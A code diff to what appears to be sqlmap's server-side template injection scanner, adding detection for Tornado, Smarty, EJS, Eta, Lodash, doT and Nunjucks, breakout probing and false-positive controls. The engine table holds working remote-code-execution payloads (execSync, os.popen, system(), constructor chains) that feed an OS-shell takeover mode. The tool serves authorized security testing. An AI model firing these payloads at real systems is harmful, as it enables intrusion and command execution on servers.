@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -14,6 +14,7 @@ from collections import namedtuple
 from lib.core.common import beep
 from lib.core.common import randomInt
 from lib.core.common import randomStr
+from lib.core.common import urldecode
 from lib.core.convert import getUnicode
 from lib.core.convert import htmlUnescape
 from lib.core.data import conf
@@ -25,9 +26,15 @@ from lib.core.enums import PLACE
 from lib.core.settings import SSTI_ERROR_SIGNATURES
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
-from lib.utils.nonsql import ratio as _ratio
 from lib.utils.nonsql import blockedStatus
-from thirdparty.six.moves.urllib.parse import quote as _quote
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import quote as _quote
+from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportText
+from lib.utils.nonsql import skipParameter
+from lib.utils.nonsql import storeAbility
 
 
 SSTI_PLACES = (PLACE.GET, PLACE.POST, PLACE.COOKIE, PLACE.CUSTOM_POST)
@@ -70,6 +77,12 @@ def _degroup(text):
     return re.sub(u"(?<=\\d)[,\u00a0\u202f\u2009']" + u"(?=\\d)", "", getUnicode(text))
 
 
+def _nodeRce(fmt):
+    # Note: ES modules don't have the 'mainModule', while the older versions of Node.js don't have the 'getBuiltinModule'
+    return (((fmt % "process.mainModule.require('child_process').execSync('{CMD}')"), "mainModule + execSync"),
+            ((fmt % "process.getBuiltinModule('child_process').execSync('{CMD}')"), "getBuiltinModule + execSync"))
+
+
 _ENGINE_TABLE = (
     # -- Python -------------------------------------------------------------------------------------------
     Engine("Jinja2", "python",
@@ -78,7 +91,8 @@ _ENGINE_TABLE = (
            ("{{", "{{ }}", "{{ unknown|filter }}"),
            "{{ %d*%d }}", "{{ (%d*%d)|safe }}",
            "{{ True }}", "{{ False }}", "True", "False",
-           None, None,  # Jinja2/Twig distinguished by trueRendered ("True"/"False" vs "1"/"")
+           # Note: Tornado renders "True"/"False" too, but it has no filters, while in Nunjucks (and JavaScript) that is still "98765"
+           "{{ 98765|float }}", "98765.0",
            "{{ %s }}",
            # Jinja2: try multiple RCE paths in order (cycler -> config -> lipsum -> attr()-chain).
            # The last one is dot-/underscore-free (filters + \x5f-escaped dunders), bypassing
@@ -87,6 +101,15 @@ _ENGINE_TABLE = (
             ("{{ config.from_envvar.__globals__.__builtins__.__import__('os').popen('{CMD}').read() }}", "config.from_envvar chain"),
             ("{{ lipsum.__globals__.os.popen('{CMD}').read() }}", "lipsum.__globals__"),
             ("{{ cycler|attr('\\x5f\\x5finit\\x5f\\x5f')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('os')|attr('popen')('{CMD}')|attr('read')() }}", "attr() filter chain (dot/underscore-free)"))),
+    Engine("Tornado", "python",
+           "{{", "}}",
+           r"(?i)(?:tornado\.template|tornado[/\\]template\.py)",
+           ("{{", "{{ }}", "{% unknown %}"),
+           "{{ %d*%d }}", "{% raw %d*%d %}",
+           "{{ True }}", "{{ False }}", "True", "False",
+           "{{ datetime.date.min }}", "0001-01-01",     # Note: module 'datetime' is a part of the namespace
+           "{{ %s }}",
+           (("{{ __import__('os').popen('{CMD}').read() }}", "__import__('os').popen"),)),
     Engine("Mako", "python",
            "${", "}",
            r"(?i)(?:mako\.exceptions\.\w+|mako\.runtime|CompileException|SyntaxException)",
@@ -116,6 +139,16 @@ _ENGINE_TABLE = (
             ("{{ ['{CMD}']|filter('shell_exec') }}", "filter('shell_exec')"),
             ("{{ ['{CMD}', '']|sort('system')|join }}", "sort('system') sandbox escape"),
             ("{{ ['{CMD}']|map('system')|join }}", "map('system') sandbox escape"))),
+    Engine("Smarty", "php",
+           "{", "}",
+           r"(?i)(?:Smarty\\?\w*Exception|Syntax error in template)",
+           ("{", "{if}", "{$x|}"),
+           "{%d*%d}", "{(%d*%d) nofilter}",
+           "{true}", "{false}", "1", "",
+           "{'sstimark'|upper}", "SSTIMARK",
+           "{%s}",
+           # Note: Smarty 5 refuses the PHP functions
+           (("{system('{CMD}')}", "system()"),)),
     # -- Java ---------------------------------------------------------------------------------------------
     Engine("Freemarker", "java",
            "${", "}",
@@ -162,8 +195,9 @@ _ENGINE_TABLE = (
            "${%d*%d}", "",
            "${true}", "${false}", "true", "false",
            # SpEL Java method call (Freemarker uses '?upper_case', not '.toUpperCase()' -> errors
-           # there), giving an intrinsic, non-empty discriminator from Freemarker in '${ }'
-           "${'sstimark'.toUpperCase()}", "SSTIMARK",
+           # there), giving an intrinsic, non-empty discriminator from Freemarker in '${ }' (Note: there is no replaceFirst()
+           # in JavaScript, where Lodash uses the same delimiters)
+           "${'sstimark'.toUpperCase().replaceFirst('SS','TT')}", "TTTIMARK",
            "${%s}",
            # SpEL: read the process stdout (so output is captured, not just a Process object);
            # then a blind exec; then the OGNL form for engines that parse OGNL instead of SpEL
@@ -189,11 +223,57 @@ _ENGINE_TABLE = (
            ("<%=", "<%", "<%#", "<%= foo.unknown_method %>"),
            "<%= %d*%d %>", "<%= raw %d*%d %>",
            "<%= true %>", "<%= false %>", "true", "false",
-           "<%= defined? Rails %>", "",
+           "<%= 'sstimark'.upcase %>", "SSTIMARK",
            "<%= %s %>",
            # ERB: backtick captures output; system() returns only exit status
            (("<%= `{CMD}` %>", "backtick"),)),
     # -- Node.js ------------------------------------------------------------------------------------------
+    Engine("EJS", "nodejs",
+           "<%=", "%>",
+           r"(?i)(?:\bejs:\d+|node_modules/ejs/|Could not find matching close tag for)",
+           ("<%=", "<%"),
+           "<%= %d*%d %>", "<%- %d*%d %>",
+           "<%= true %>", "<%= false %>", "true", "false",
+           "<%= 'ssti' + typeof __append %>", "sstifunction",     # Note: internal variable of the compiled template
+           "<%= %s %>",
+           _nodeRce("<%%= %s %%>")),
+    Engine("Eta", "nodejs",
+           "<%=", "%>",
+           r"(?:node_modules/eta/|EtaParseError|EtaRuntimeError|Bad template syntax)",
+           ("<%=", "<%"),
+           "<%= %d*%d %>", "<%- %d*%d %>",
+           "<%= true %>", "<%= false %>", "true", "false",
+           "<%= 'ssti' + typeof __eta %>", "sstiobject",     # Note: internal variable of the compiled template
+           "<%= %s %>",
+           _nodeRce("<%%= %s %%>")),
+    Engine("Lodash/Underscore", "nodejs",
+           "<%=", "%>",
+           r"(?i)node_modules/(?:lodash|underscore)",
+           ("<%=", "<%"),
+           "<%= %d*%d %>", "<%- %d*%d %>",
+           "<%= true %>", "<%= false %>", "true", "false",
+           "<%= 'ssti' + typeof __p %>", "sstistring",     # Note: internal variable of the compiled template
+           "<%= %s %>",
+           _nodeRce("<%%= %s %%>")),
+    Engine("doT", "nodejs",
+           "{{=", "}}",
+           r"(?i)node_modules/dot/",
+           ("{{=", "{{= }}"),
+           "{{= %d*%d }}", "",
+           "{{= true }}", "{{= false }}", "true", "false",
+           None, None,  # '{{=' is unique in the table
+           "{{= %s }}",
+           _nodeRce("{{= %s }}")),
+    Engine("Nunjucks", "nodejs",
+           "{{", "}}",
+           r"(?i)(?:nunjucks|Template render error)",
+           ("{{", "{{ }}", "{{ unknown() }}"),
+           "{{ %d*%d }}", "{{ (%d*%d)|safe }}",
+           "{{ true }}", "{{ false }}", "true", "false",
+           "{{ 'sstimark'.toUpperCase() }}", "SSTIMARK",
+           "{{ %s }}",
+           (("{{ range.constructor('c',\"return process.mainModule.require('child_process').execSync(c)+''\")('{CMD}') }}", "range.constructor + mainModule"),
+            ("{{ range.constructor('c',\"return process.getBuiltinModule('child_process').execSync(c)+''\")('{CMD}') }}", "range.constructor + getBuiltinModule"))),
     Engine("Pug/Jade", "nodejs",
            "#{", "}",
            r"(?i)(?:pug|jade|Cannot read propert|is not a function|TypeError|ReferenceError)",
@@ -217,8 +297,12 @@ _ENGINE_TABLE = (
 
 
 
+# What closes the existing expression (e.g. '"}}' for {{ "Hello " + "VALUE" }}), by (place, parameter)
+_breakouts = {}
+
+
 def _delim(place):
-    return (conf.cookieDel or ';') if place == PLACE.COOKIE else '&'
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 
 def _confParameters(place):
@@ -229,10 +313,18 @@ def _confParameters(place):
 
 
 def _originalValue(place, parameter):
+    """Original value of the parameter, along with what closes the expression that the value is a part of (if any)"""
+
+    return (_plainValue(place, parameter) or "") + _breakouts.get((place, parameter), "")
+
+
+def _plainValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     for segment in _confParameters(place).split(_delim(place)):
         name, _, value = segment.partition('=')
         if name.strip() == parameter:
-            return value
+            return urldecode(value, convall=True, spaceplus=place != PLACE.COOKIE)     # Note: encoded (back) in _send()
     return conf.paramDict.get(place, {}).get(parameter) or ""
 
 
@@ -257,35 +349,42 @@ def _replaceSegment(place, parameter, value):
     return delimiter.join(retVal)
 
 
-def _send(place, parameter, value):
+def _send(place, parameter, value, errorBody=False):
     """Issue a single HTTP request with the target parameter set to `value`.
     Temporarily mutates conf.parameters so sqlmap's normal request machinery
     (URL construction, cookies, headers, encodings) is fully preserved."""
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     old_params = conf.parameters.get(place, "")
-    # URL-encode the injected value so payload metacharacters survive on the wire: '%' (OGNL/ERB
-    # delimiters, e.g. Struts2 '%{...}'), '#' (OGNL context vars / fragment delimiter), and '&'/'='/
-    # space would otherwise be mangled or split by the server before the template ever sees them.
-    conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
+    kwargs = {"raise404": False, "silent": True}
+    if place == PLACE.CUSTOM_POST:
+        payload = customPostPayload(place, parameter, value)
+        if payload is None:
+            return None
+        kwargs["post"] = payload
+    else:
+        # URL-encode the injected value so payload metacharacters survive on the wire: '%' (OGNL/ERB
+        # delimiters, e.g. Struts2 '%{...}'), '#' (OGNL context vars / fragment delimiter), and '&'/'='/
+        # space would otherwise be mangled or split by the server before the template ever sees them.
+        conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
+        if place == PLACE.COOKIE:
+            kwargs["cookie"] = conf.parameters[place]
 
     try:
-        kwargs = {"raise404": False, "silent": True}
         if conf.verbose >= 3:
             logger.log(CUSTOM_LOGGING.PAYLOAD, "%s=%s" % (parameter, value))
         page, _, code = Request.getPage(**kwargs)
         # a transport failure or a BLOCKED/ERROR status (5xx, 403/429) is not a usable oracle sample -
-        # signal None so the detection routines (which reject None) can never decide on it
-        if blockedStatus(code):
+        # signal None so the detection routines (which reject None) can never decide on it. Error
+        # probes opt into keeping a 5xx body because template exceptions commonly arrive with HTTP 500.
+        if blockedStatus(code) and not (errorBody and code >= 500):
             return None
         return page or ""
     except Exception as ex:
         logger.debug("SSTI probe request failed: %s" % getUnicode(ex))
         return None
     finally:
-        conf.parameters[place] = old_params
+        if place != PLACE.CUSTOM_POST:
+            conf.parameters[place] = old_params
 
 
 def _isError(page, engine):
@@ -311,7 +410,7 @@ def _boolean(truthy, falsy):
         return None
 
     truePage2 = truthy()
-    if _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
+    if truePage2 is None or _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
         return None
 
     falsePage = falsy()
@@ -319,7 +418,7 @@ def _boolean(truthy, falsy):
         return None
 
     falsePage2 = falsy()
-    if _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
+    if falsePage2 is None or _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
         return None
 
     if _ratio(truePage, falsePage) < UPPER_RATIO_BOUND:
@@ -364,17 +463,16 @@ def _probeArithmetic(place, parameter, engine):
         text1 = getUnicode(page1)
         text2 = getUnicode(page2)
 
-        # Raw payload reflection means the template did NOT execute
-        if p1 in text1 or p2 in text2:
-            continue
-
         # Match against a digit-group-stripped copy so a grouped result (e.g. FreeMarker's
-        # "132,678") still counts; the raw-reflection check above stays on the original text.
+        # "132,678") still counts. Note: reflected payload carries only the operands, hence a page
+        # that both repeats the value (e.g. inside of a search box) and evaluates it counts too
         norm1, norm2 = _degroup(text1), _degroup(text2)
 
         # Each result must appear in its own response and NOT in the other
         if result1 in norm1 and result2 not in norm1 and result2 in norm2 and result1 not in norm2:
-            return True
+            # Note: same expression without the template syntax must not be evaluated (e.g. page being a calculator)
+            control = _send(place, parameter, original + " %d*%d" % (a, b))
+            return control is not None and result1 not in _degroup(control)
 
     return False
 
@@ -388,10 +486,11 @@ def _probeError(place, parameter, engine):
 
     for probe in engine.errorProbes:
         payload = original + probe
-        page = _send(place, parameter, payload)
+        page = _send(place, parameter, payload, errorBody=True)
         if not page:
             continue
-        if _isError(page, engine):
+        # Note: page mentioning the engine in its regular content (e.g. documentation) or reflecting the words from the probe is not an error
+        if _isError(page, engine) and not _isError(_send(place, parameter, original + re.sub(r"\W+", " ", probe), errorBody=True), engine):
             return page
     return None
 
@@ -419,12 +518,14 @@ def _probeFamily(place, parameter, engine, cache):
 
     payload = (_originalValue(place, parameter) or "") + engine.delimiter + "1/0" + engine.delimiterClose
     if payload not in cache:
-        cache[payload] = _send(place, parameter, payload)
+        cache[payload] = _send(place, parameter, payload, errorBody=True)
     page = cache[payload]
     if not page:
         return None
 
     text = getUnicode(page)
+    if any(regex.search(getUnicode(_send(place, parameter, _originalValue(place, parameter) or "", errorBody=True) or "")) for _, regex in _FAMILY_DIVZERO if regex.search(text)):
+        return None                          # part of the regular content
     if payload in text:                      # raw reflection -> template did not execute it
         return None
     for family, regex in _FAMILY_DIVZERO:
@@ -455,12 +556,24 @@ def _probeDistinguishing(place, parameter, engine):
     if probe in text:
         return False
 
-    if engine.distinguishingResult:
-        return engine.distinguishingResult in text
+    # Note: same text without the template syntax - it must neither have the expected result (e.g. page that turns everything
+    # into uppercase), nor be the same as the original one (e.g. parameter not being used at all)
+    control = _send(place, parameter, original + re.sub(r"\W+", "", probe))
+    if control is None:
+        return False
 
-    # Empty-result (comment-style) probe: response must stay similar to baseline
-    baseline = _send(place, parameter, original)
-    return _ratio(page, baseline) >= UPPER_RATIO_BOUND
+    if engine.distinguishingResult:
+        return engine.distinguishingResult in text and engine.distinguishingResult not in getUnicode(control)
+
+    # Empty-result (comment-style) probe: response must stay similar to baseline (Note: repeated for different
+    # values as a page changing on its own, or being only slightly dependent on the value, passes it by chance)
+    for suffix in ("", randomStr(4, lowercase=True), randomStr(8, lowercase=True)):
+        baseline = _send(place, parameter, original + suffix)
+        page = _send(place, parameter, original + suffix + probe)
+        control = _send(place, parameter, original + suffix + re.sub(r"\W+", "", probe))
+        if None in (baseline, page, control) or _ratio(page, baseline) < UPPER_RATIO_BOUND or _ratio(control, baseline) >= UPPER_RATIO_BOUND:
+            return False
+    return True
 
 
 def _detectBoolean(place, parameter, engine):
@@ -476,7 +589,7 @@ def _detectBoolean(place, parameter, engine):
 
     truePage = _send(place, parameter, truePayload)
     falsePage = _send(place, parameter, falsePayload)
-    if not truePage or not falsePage:
+    if truePage is None or falsePage is None:
         return None
 
     trueText, falseText = getUnicode(truePage), getUnicode(falsePage)
@@ -499,6 +612,17 @@ def _detectBoolean(place, parameter, engine):
             return None
         if engine.trueRendered not in trueText or engine.trueRendered in falseText:
             return None
+
+        # Note: 'true' and 'false' could be just remains of the reflected payload (e.g. page that strips special characters),
+        # hence the same has to be rendered for a comparison, where such words are not used
+        if engine.trueRendered.lower() in engine.booleanTrue.lower():
+            a, b = randomInt(3), randomInt(3)
+            conditions = (str(a), "0") if engine.name == "Handlebars" else ("(%d==%d)" % (a, a), "(%d==%d)" % (a + b, a))     # Note: Handlebars doesn't have operators
+            for condition, expected in zip(conditions, (True, False)):
+                payload = re.sub(r"\b(?:%s)\b" % ("[Tt]rue" if expected else "[Ff]alse"), condition, engine.booleanTrue if expected else engine.booleanFalse)
+                page = _send(place, parameter, original + payload)
+                if page is None or (engine.trueRendered in getUnicode(page)) != expected:
+                    return None
 
     return _boolean(lambda p=truePayload: _send(place, parameter, p),
                     lambda p=falsePayload: _send(place, parameter, p))
@@ -525,7 +649,7 @@ def _familyUniquelyIdentifies(engine):
 # Delimiters shared by more than one engine in _ENGINE_TABLE; a match on any of these
 # needs the full cross-engine comparison to disambiguate (Jinja2/Twig/Handlebars for
 # "{{", Freemarker/SpringEL/Mako for "${"). Any other delimiter is unique to one engine.
-_SHARED_DELIMITERS = frozenset(("{{", "${"))
+_SHARED_DELIMITERS = frozenset(("{{", "${", "<%="))
 
 
 def _fingerprint(place, parameter):
@@ -552,7 +676,7 @@ def _fingerprint(place, parameter):
             score += 3
 
         # Phase 2: Boolean oracle
-        if _detectBoolean(place, parameter, engine):
+        if _detectBoolean(place, parameter, engine) is not None:
             evidence["boolean"] = True
             score += 2
 
@@ -596,6 +720,7 @@ def _fingerprint(place, parameter):
         _FAMILY = {
             "{{": "Jinja2/Twig/Handlebars-like",
             "${": "Freemarker/SpringEL/Mako-like",
+            "<%=": "ERB/EJS-like",
         }
         if bestEngine.delimiter in _FAMILY:
             if (bestEvidence.get("error") or
@@ -610,18 +735,44 @@ def _fingerprint(place, parameter):
 
     # weak signals only (parser reachable, but NO evaluation proof) -> informational, NOT confirmed
     if bestEngine and bestScore >= 1:
-        logger.info("%s parameter '%s' reaches a template parser (evidence: %s) but SSTI is NOT "
-                    "confirmed - no arithmetic/boolean evaluation proof" % (place, parameter, ",".join(sorted(bestEvidence)) or "error"))
+        logger.info("%s parameter '%s' reaches a template parser (evidence: %s) but SSTI could not "
+                    "be confirmed (no expression evaluation)" % (place, parameter, ", ".join(sorted(bestEvidence)) or "error"))
         return None, None
 
     # generic parser-family error only -> informational, never a confirmed engine
     for suffix in ("{{", "${", "<%=", "#{"):
-        page = _send(place, parameter, _originalValue(place, parameter) + suffix)
+        page = _send(place, parameter, _originalValue(place, parameter) + suffix, errorBody=True)
         backend = _backendFromError(page) if page else None
-        if backend:
-            logger.info("%s parameter '%s' triggers a %s template-parser error, but SSTI is NOT "
-                        "confirmed (no evaluation proof)" % (place, parameter, backend))
+        if backend and not _backendFromError(_send(place, parameter, _originalValue(place, parameter), errorBody=True)):
+            logger.info("%s parameter '%s' triggers a template parser error (%s), but SSTI could not be "
+                        "confirmed (no expression evaluation)" % (place, parameter, backend))
             break
+
+    return None, None
+
+
+def _breakOut(place, parameter):
+    """Looks for a value being a part of an already existing expression (e.g. {{ "Hello " + "VALUE" }}). It has to be
+    closed first, and all of the other probes and payloads can be used right after"""
+
+    key = (place, parameter)
+    a, b = randomInt(3), randomInt(3)
+    tested = set()
+
+    for engine in _ENGINE_TABLE:
+        if not engine.arithmeticFmt or engine.delimiter in tested:
+            continue
+        tested.add(engine.delimiter)
+
+        for quote in ('"', "'", ""):
+            prefix = "%s%s" % (quote, engine.delimiterClose)
+            page = _send(place, parameter, _plainValue(place, parameter) + prefix + _arithmeticPayload(engine.arithmeticFmt, a, b))
+            if str(a * b) in _degroup(page or ""):
+                _breakouts[key] = prefix
+                retVal, evidence = _fingerprint(place, parameter)
+                if retVal:
+                    return retVal, evidence
+                del _breakouts[key]
 
     return None, None
 
@@ -641,13 +792,11 @@ def sstiScan():
         logger.info("%s header is vulnerable to SSTI (back-end: 'Struts2 (OGNL)', CVE-2017-5638)" % HTTP_HEADER.CONTENT_TYPE)
         if conf.beep:
             beep()
-        report = ("---\nParameter: %s ((custom) HEADER)\n    Type: SSTI\n"
-                  "    Title: Struts2 OGNL injection via Content-Type header (CVE-2017-5638)\n"
-                  "    Payload: %s: %%{(#_memberAccess=...).(...)}\n---" % (HTTP_HEADER.CONTENT_TYPE, HTTP_HEADER.CONTENT_TYPE))
-        conf.dumper.singleString(report)
+        reportFinding(HTTP_HEADER.CONTENT_TYPE, PLACE.CUSTOM_HEADER, "SSTI", "Struts2 OGNL injection via Content-Type header (CVE-2017-5638)", "%{(#_memberAccess=...).(...)}", "Struts2 (OGNL)")
+        storeAbility("os")
         if not any(conf.get(_) for _ in ("osCmd", "osShell")):
-            logger.info("the back-end 'Struts2 (OGNL)' allows OS command execution via this injection; "
-                        "you are advised to try '--os-shell' (interactive) or '--os-cmd=<command>' (single command)")
+            logger.info("the back-end 'Struts2 (OGNL)' allows OS command execution via this injection. "
+                        "You are advised to try switch '--os-shell' (interactive) or option '--os-cmd' (single command)")
         if conf.get("osCmd"):
             _dumpS2045(conf.url, conf.osCmd)
         if conf.get("osShell"):
@@ -655,7 +804,7 @@ def sstiScan():
 
     if not conf.paramDict:
         if not struts2:
-            logger.error("no request parameters to test (use --data, GET params, or similar)")
+            logger.error("no parameter(s) found for testing (e.g. provide GET parameters or option '--data')")
         else:
             logger.info("SSTI scan complete")
         return
@@ -668,13 +817,16 @@ def sstiScan():
         if place == PLACE.COOKIE and conf.level < 2:
             continue
         for parameter in list(conf.paramDict[place].keys()):
-            if conf.testParameter and parameter not in conf.testParameter:
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
             logger.info("testing SSTI on %s parameter '%s'" % (place, parameter))
 
+            _breakouts.pop((place, parameter), None)
             engine, evidence = _fingerprint(place, parameter)
+            if not engine:
+                engine, evidence = _breakOut(place, parameter)
             if engine:
                 found.append((place, parameter, engine, evidence))
                 logger.info("%s parameter '%s' is vulnerable to SSTI (back-end: '%s')" % (place, parameter, engine.name))
@@ -689,13 +841,12 @@ def sstiScan():
                 else:
                     payload = _originalValue(place, parameter) + engine.booleanTrue
                 title = "SSTI %s injection" % engine.name
-                report = "---\nParameter: %s (%s)\n    Type: SSTI\n    Title: %s\n    Payload: %s=%s\n---" % (parameter, place, title, parameter, payload)
-                conf.dumper.singleString(report)
+                reportFinding(parameter, place, "SSTI", title, payload, engine.name)
 
                 if evidence.get("arithmetic"):
-                    logger.info("in-band arithmetic proof confirmed (control-pair)")
+                    logger.info("template expression evaluation confirmed (arithmetic)")
                 if evidence.get("boolean"):
-                    logger.info("boolean oracle confirmed")
+                    logger.info("boolean-based inference confirmed")
 
     if not found:
         if tested:
@@ -722,6 +873,7 @@ def sstiScan():
         for pl, pr, en, ev in candidates:
             if _probeRce(pl, pr, en):
                 rceSlot = (pl, pr, en, ev)
+                storeAbility("os")
                 break
 
         # `--ssti` is an auxiliary, self-contained switch, so once SSTI is confirmed we AUTOMATICALLY
@@ -731,24 +883,24 @@ def sstiScan():
         if not wantsTakeover:
             if rceSlot:
                 _, _, en, _ = rceSlot
-                logger.info("the back-end '%s' allows OS command execution via %s parameter '%s'; you "
-                            "are advised to try '--os-shell' (interactive) or '--os-cmd=<command>' "
+                logger.info("the back-end '%s' allows OS command execution via %s parameter '%s'. You "
+                            "are advised to try switch '--os-shell' (interactive) or option '--os-cmd' "
                             "(single command)" % (en.name, rceSlot[0], rceSlot[1]))
         # --os-cmd / --os-shell: RCE via SSTI (reuses existing SQL takeover flags)
         elif not candidates:
-            logger.error("takeover requires an exact engine fingerprint and confirmed proof "
-                         "(arithmetic or boolean oracle); none of the confirmed vectors qualify")
+            logger.error("OS takeover requires an exact template engine fingerprint and a confirmed expression evaluation "
+                         "(arithmetic or boolean-based), which none of the vulnerable parameters provide")
         else:
             # prefer the capability-verified vector; fall back to the first takeover-capable candidate
             # (the user explicitly asked, and _executeCommand carries its own capture fallbacks)
             pl, pr, en, ev = rceSlot or candidates[0]
             if conf.get("osCmd"):
-                _executeCommand(pl, pr, en, conf.osCmd)
+                _executeCommand(pl, pr, en, conf.osCmd, rceSlot is not None)
 
             # Interactive shell runs even under --batch (mirrors the SQL --os-shell, which reads
             # commands straight from the terminal); EOF / 'exit' / 'quit' leaves it.
             if conf.get("osShell"):
-                _osShell(lambda cmd: _executeCommand(pl, pr, en, cmd))
+                _osShell(lambda cmd: _executeCommand(pl, pr, en, cmd, rceSlot is not None))
 
     logger.info("SSTI scan complete")
 
@@ -999,7 +1151,7 @@ def _framedOutput(page, start, end):
     return page[i:j].strip()
 
 
-def _executeCommand(place, parameter, engine, cmd):
+def _executeCommand(place, parameter, engine, cmd, confirmed=False):
     """Execute an OS command via the engine's RCE payloads. Preferred capture brackets the command's
     output between two random markers so it slices out cleanly - immune to dynamic page material and to
     reflection. Falls back to a baseline diff for engines whose RCE payload does not run through a shell
@@ -1038,28 +1190,31 @@ def _executeCommand(place, parameter, engine, cmd):
                         out = htmlUnescape(out[len("&lt;"):]).strip()
                     elif out.startswith("<"):       # raw output
                         out = out[len("<"):].strip()
-                conf.dumper.singleString("\nos-shell (%s) [%s]:\n%s" % (cmd, description, out))
+                reportText("\nos-shell (%s) [%s]:\n" % (cmd, description), cmd, out, "command")
                 return
 
     # (2) file-based capture (JDK-hardened Java engines) - reflection-proof (reads a file we wrote)
     output = _fileRceCapture(place, parameter, engine, original, cmd,
                              lambda readPayload, page: _commandOutput(page, baseline, original, readPayload, engine))
     if output is not None:
-        conf.dumper.singleString("\nos-shell (%s) [file-based]:\n%s" % (cmd, output))
+        reportText("\nos-shell (%s) [file-based]:\n" % cmd, cmd, output, "command")
         return
 
     # (3) LAST resort: unframed payload + baseline diff. This channel is NOT reflection-proof - a
     # baseline difference can be dynamic page material (a rotating CSRF token, timestamp, ad, request
-    # id), so its output is shown only with an explicit UNVERIFIED caveat, never as clean stdout. The
-    # command DID execute (blind), but the displayed text may not be its output.
+    # id) or an evaluated payload (e.g. `id` is just a text in JavaScript), so its output is shown only with
+    # an explicit UNVERIFIED caveat, never as clean stdout. Command was run only if _probeRce() has proven it.
     for payloadTemplate, description in engine.rcePayloads:
         payload = payloadTemplate.replace("{CMD}", safeCmd)
         page = _send(place, parameter, original + payload)
         output = _commandOutput(page, baseline, original, payload, engine)
         if output is not None:
-            logger.warning("blind execution confirmed but no reflection-proof output channel; the text "
-                           "below is an UNVERIFIED baseline diff and may include dynamic page material")
-            conf.dumper.singleString("\nos-shell (%s) [%s, UNVERIFIED diff]:\n%s" % (cmd, description, output))
+            if confirmed:
+                logger.warning("command execution confirmed, but its output could not be reliably "
+                               "retrieved (text below might contain unrelated page content)")
+            else:
+                logger.warning("command execution could not be confirmed (text below might be just a part of the page)")
+            reportText("\nos-shell (%s) [%s, UNVERIFIED diff]:\n" % (cmd, description), cmd, output, "command", "The command was run, but this could be just a part of the page" if confirmed else "It is not certain that the command was run, as this could be just a part of the page")
             return
 
     logger.warning("no output received for OS command '%s'" % cmd)
@@ -1153,6 +1308,6 @@ def _dumpS2045(url, cmd):
     """Run one command via the S2-045 vector and report its output (or a no-output warning)."""
     output = _executeStruts2Header(url, cmd)
     if output is not None:
-        conf.dumper.singleString("\nos-shell (%s) [S2-045 Content-Type]:\n%s" % (cmd, output))
+        reportText("\nos-shell (%s) [S2-045 Content-Type]:\n" % cmd, cmd, output, "command")
     else:
         logger.warning("no output received for OS command '%s'" % cmd)
